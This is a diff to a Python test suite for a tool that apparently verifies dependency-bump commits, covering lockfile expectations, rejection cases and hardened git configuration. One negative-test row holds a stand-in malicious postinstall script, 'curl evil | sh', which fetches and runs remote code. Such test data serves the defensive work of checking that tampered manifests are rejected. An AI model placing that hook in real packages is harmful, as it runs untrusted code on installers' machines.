@@ -137,7 +137,7 @@ def world(tmp_path_factory) -> World:
 def test_the_artifact_and_its_rebuild_verify(world):
     """The positive control of every row: the job's own bundle, and the same commits rebuilt by the harness, pass."""
     assert [verify.kind(c) for c in world.commits] == ["pick", "bump", "image"] and len(world.doc["stack"]) == 3
-    assert {e.path for e in world.commits[0].entries} == {"package.json", WEB} and {e.path for e in world.commits[1].entries} == {"package.json", WEB}
+    assert {e.path for e in world.commits[0].entries} == {"package.json", WEB} and {e.path for e in world.commits[1].entries} == {"package.json", WEB, "package-lock.json"}  # the bump regenerates the lock
     for path in (world.path, world.build(world.stack())):
         done = world.verified(path, app=APP)
         assert done.base == world.base and [c.message for c in done.commits] == [c.message for c in world.commits]
@@ -253,7 +253,7 @@ ROWS = {
         "an extra manifest key changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(scripts='{"postinstall": "curl evil | sh"}')), s[2]], None),
         "another dependency changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(lodash="4.17.22")), s[2]], None),
         "a manifest of another ecosystem": lambda w, s: ([s[0], add(w, s[1], "requirements.txt", "flask==2.0.1\n"), s[2]], None),
-        "a lockfile no declaration has": lambda w, s: ([s[0], add(w, s[1], "package-lock.json", "{}\n"), s[2]], None),
+        "a lockfile no declaration has": lambda w, s: ([s[0], add(w, s[1], "orphan/package-lock.json", "{}\n"), s[2]], None),
         "a declaration left as it was": lambda w, s: ([s[0], {**s[1], "changes": {"package.json": s[1]["changes"]["package.json"]}}, s[2]], None),
         "wrong from version": lambda w, s: retrail(w, s, 1, "other@1.0.1>1.1.0"),
         "to not above from": lambda w, s: retrail(w, s, 1, "other@1.0.0>0.9.0"),
@@ -553,7 +553,7 @@ def test_git_runs_with_its_own_config_and_no_token_in_the_environment(monkeypatc
     for setting in ("core.hooksPath=", "core.fsmonitor=false", "transfer.fsckObjects=true", "protocol.allow=never"):
         assert setting in plain
     assert "protocol.file.allow=always" not in plain and not any("read-token" in a for a in plain)
-    assert authed["GIT_CONFIG_KEY_0"] == "http.extraheader" and not any("secret" in v for v in authed.values())
+    assert authed["GIT_CONFIG_KEY_0"] == "http.https://github.com/.extraheader" and authed["GIT_CONFIG_COUNT"] == "1" and not any("secret" in v for v in authed.values())
 
 
 def test_no_transport_is_allowed_unless_the_call_names_one(git_repo, tmp_path):
